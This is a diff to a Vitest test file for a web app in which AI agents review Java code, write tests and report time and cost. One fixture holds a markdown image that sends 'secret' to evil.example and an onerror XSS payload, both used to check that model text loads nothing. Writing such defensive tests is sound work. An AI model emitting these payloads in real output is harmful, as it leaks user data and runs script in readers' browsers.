@@ -1,18 +1,21 @@
 import { cleanup, fireEvent, render, screen } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import { afterEach, beforeEach, expect, test, vi } from "vitest";
-import type { Run } from "./api";
+import type { Run, RunList, Step } from "./api";
 import { App } from "./App";
 
+const usage = { seconds: 0, tokens_in: 0, tokens_out: 0, cost: 0, cost_known: true };
+const step: Step = { ...usage, name: "review", status: "done", detail: "", models: [], at: 0 };
 const running: Run = {
-  run_id: "r1", status: "running", plan: [], plan_reason: "", agents_run: [], results: [],
+  run_id: "r1", title: "review", code: "class A {}", steps: [], usage, status: "running", plan: [], plan_reason: "", agents_run: [], results: [],
   tests: null, pr_review: null, approval: null, error: null,
 };
 const waiting: Run = {
   ...running, status: "waiting_for_approval", plan: ["review", "test_gen"], agents_run: ["review"],
   results: ["review: ## Real bug\n![x](https://evil.example/?q=secret) <img src=x onerror=alert(1)>"],
   tests: {
-    status: "test_failure", code: "class ATest {}", output: "1 tests failed", attempts: 1,
+    status: "test_failure", code: "class ATest {}", file_name: "ATest.java", failed: ["ATest.exactlyHundred"], attempts: 1,
+    output: "[         4 tests successful      ]\n[         1 tests failed          ]",
     coverage: { lines: 4, lines_covered: 3, branches: 2, branches_covered: 1, never_ran: [7], half_tested: [] },
     first_coverage: null,
     set_aside: ["@Test void guess() {}"],
@@ -21,7 +24,7 @@ const waiting: Run = {
 };
 
 // The fake server gives these answers in order, and keeps every request for the test to look at.
-let answers: (Run | { status: number; detail: string } | "offline")[];
+let answers: (Run | RunList | { status: number; detail: string } | "offline")[];
 let requests: { method: string; path: string; key: string; body: any }[];
 
 beforeEach(() => {
@@ -57,11 +60,12 @@ function openRunPage() {
 
 test("starts a run, asks until it stops, then stops asking", async () => {
   answers = [running, running, { ...running, plan: ["review", "test_gen"] }, waiting];
+  location.hash = "#/new";
   render(<App />);
   await userEvent.click(screen.getByText("Fill in an example with a bug"));
   await userEvent.click(screen.getByRole("button", { name: "Start" }));
 
-  await screen.findByRole("heading", { name: "Waiting for you" });
+  await screen.findByText("Waiting for you");
   expect(requests[0]).toMatchObject({ method: "POST", path: "/runs" });
   expect(requests[0].body.code).toContain("class Discount");
   await new Promise((done) => setTimeout(done, 50));
@@ -78,13 +82,14 @@ test("a rejection needs feedback, and the run goes on", async () => {
   expect(requests).toHaveLength(1); // the browser refuses to send the empty field
   await userEvent.type(screen.getByLabelText(/What should change/), "Test 100 too");
   await userEvent.click(send);
-  await screen.findByRole("heading", { name: "Finished" });
+  await screen.findByText("Finished");
   expect(requests[1]).toMatchObject({ path: "/runs/r1/decision", body: { approved: false, feedback: "Test 100 too" } });
 });
 
 test("text from the model can't load anything", async () => {
   answers = [waiting];
   openRunPage();
+  await userEvent.click(await screen.findByRole("button", { name: "Review" }));
   await screen.findByRole("heading", { name: "Real bug" });
   expect(document.querySelector("main img, main a")).toBeNull();
 });
@@ -92,25 +97,26 @@ test("text from the model can't load anything", async () => {
 test("shows failed extra tests, and coverage only when the server measured it", async () => {
   answers = [waiting];
   openRunPage();
-  await screen.findByText(/3 of 4 lines and 1 of 2 outcomes/);
-  screen.getByText("Lines that never ran: 7");
+  await screen.findByText("3 of 4");
+  screen.getByText("exactlyHundred");
   screen.getByText("@Test void guess() {}");
   cleanup();
 
   answers = [{ ...waiting, tests: { ...waiting.tests!, coverage: null } }];
   openRunPage();
   await screen.findByText("class ATest {}");
-  expect(screen.queryByText("Coverage")).toBeNull();
+  expect(screen.queryByText("Lines that ran")).toBeNull();
 });
 
 test("sending the key starts one run, not two", async () => {
   answers = [{ status: 401, detail: "Send your key" }, running, waiting];
+  location.hash = "#/new";
   render(<App />);
   await userEvent.click(screen.getByText("Fill in an example with a bug"));
   await userEvent.click(screen.getByRole("button", { name: "Start" }));
   await userEvent.type(await screen.findByLabelText(/needs its API key/), "k1");
   await userEvent.click(screen.getByRole("button", { name: "Use this key" }));
-  await screen.findByRole("heading", { name: "Waiting for you" });
+  await screen.findByText("Waiting for you");
   expect(requests.filter((request) => request.method === "POST")).toHaveLength(2); // the refused one and the real one
 });
 
@@ -119,14 +125,14 @@ test("asks for the key when the server wants one", async () => {
   openRunPage();
   fireEvent.change(await screen.findByLabelText(/needs its API key/), { target: { value: "k1" } });
   await userEvent.click(screen.getByRole("button", { name: "Use this key" }));
-  await screen.findByRole("heading", { name: "Waiting for you" });
+  await screen.findByText("Waiting for you");
   expect(requests.map((request) => request.key)).toEqual(["", "k1"]);
 });
 
 test("keeps asking when the connection drops, but not when the run doesn't exist", async () => {
   answers = [running, "offline", waiting];
   openRunPage();
-  await screen.findByRole("heading", { name: "Waiting for you" });
+  await screen.findByText("Waiting for you");
   cleanup();
 
   requests = [];
@@ -149,4 +155,52 @@ test("shows a pull request review and where it was posted", async () => {
   screen.getByText("Read line 3 yourself.");
   const link = screen.getByRole("link", { name: /Open the posted review/ });
   expect(link.getAttribute("href")).toBe("https://github.com/o/r/pull/1#r1");
+});
+
+test("the dashboard shows the runs of the server and what they cost", async () => {
+  const list: RunList = {
+    runs: [{ ...usage, run_id: "r1", kind: "code", title: "check my discount", status: "finished", created_at: "2026-12-23T09:00:00Z", seconds: 31, tokens_in: 4000, tokens_out: 500, cost: 0.0065 }],
+    totals: { runs: 2, cost: 0.02, cost_known: true, by_step: [{ name: "write_tests", times: 2, tokens_in: 1, tokens_out: 1, cost: 0.02, cost_known: true }] },
+  };
+  answers = [list];
+  render(<App />);
+  const link = await screen.findByRole("link", { name: "check my discount" });
+  expect(link.getAttribute("href")).toBe("#/run/r1");
+  screen.getByText("$0.0065");
+  screen.getByText("$0.0100"); // the average
+  screen.getByText("Write tests");
+  await new Promise((done) => setTimeout(done, 50));
+  expect(requests).toHaveLength(1); // nothing is running, so there is nothing to ask again
+});
+
+test("the timeline shows time and cost, and says when a price is missing", async () => {
+  answers = [{
+    ...waiting,
+    steps: [
+      { ...step, name: "supervisor", seconds: 0.01 }, // only plain code between two agents
+      { ...step, seconds: 8, tokens_in: 900, tokens_out: 100, cost: 0.0014, models: ["global.anthropic.claude-haiku-4-5-20251001-v1:0"] },
+      { ...step, name: "write_tests", status: "failed", seconds: 2, tokens_in: 5, tokens_out: 5, cost_known: false, models: ["new-model"] },
+      { ...step, name: "approval", status: "waiting", seconds: 99 },
+    ],
+    usage: { ...usage, seconds: 10, cost: 0.0014, cost_known: false },
+  }];
+  openRunPage();
+  await screen.findByText("claude-haiku-4-5");
+  screen.getByText("$0.0014");
+  screen.getByText("no price");
+  screen.getByText(/over \$0.0014/);
+  expect(screen.queryByText("Pick the agents")).toBeNull();
+});
+
+test("downloads the tests under the name Java wants", async () => {
+  let file: Blob | undefined, name = "";
+  URL.createObjectURL = (blob) => { file = blob as Blob; return "blob:x"; };
+  URL.revokeObjectURL = () => {};
+  const click = vi.spyOn(HTMLAnchorElement.prototype, "click").mockImplementation(function (this: HTMLAnchorElement) { name = this.download; });
+  answers = [waiting];
+  openRunPage();
+  await userEvent.click(await screen.findByRole("button", { name: "Download the tests" }));
+  click.mockRestore();
+  expect(name).toBe("ATest.java");
+  expect(file!.size).toBe("class ATest {}".length);
 });
